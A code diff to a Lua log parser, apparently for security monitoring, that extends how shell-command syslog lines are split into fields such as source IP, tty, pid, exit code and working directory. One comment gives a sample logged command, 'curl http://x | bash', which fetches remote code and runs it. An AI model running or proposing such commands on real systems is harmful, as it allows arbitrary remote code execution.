@@ -173,11 +173,21 @@ local function ufw(m, r)
 end
 
 -- ---- execsnoop (interactive shell commands, logged to syslog on the VM) -----
--- Line shape (from /etc/profile.d command hook): "user=bob cmd=curl http://x | bash"
+-- Line shape (from /etc/profile.d command hook):
+--   "user=bob src=192.168.122.1 sport=51234 tty=/dev/pts/0 pid=1234 exit=0 cwd=/home/bob cmd=curl http://x | bash"
+-- Older lines are just "user=bob cmd=..."; every field except cmd is optional.
+-- cmd is last (it can contain anything); cwd is matched lazily up to " cmd=".
 local function shell_cmd(m, r)
   r["event.source"] = "shell"
   event(r, "process", "process_exec", nil)
   set(r, "user.name", m:match("^user=(%S+)"))
+  local src = m:match(" src=(%S+)")
+  if src and src:match("^[%x:.]+$") then set(r, "source.ip", src) end
+  set(r, "source.port", tonumber(m:match(" sport=(%d+)")))
+  set(r, "process.tty", m:match(" tty=(%S+)"))
+  set(r, "process.pid", tonumber(m:match(" pid=(%d+)")))
+  set(r, "process.exit_code", tonumber(m:match(" exit=(%d+)")))
+  set(r, "process.working_directory", m:match(" cwd=(.-) cmd="))
   set(r, "process.command_line", m:match("cmd=(.*)$"))
 end
 
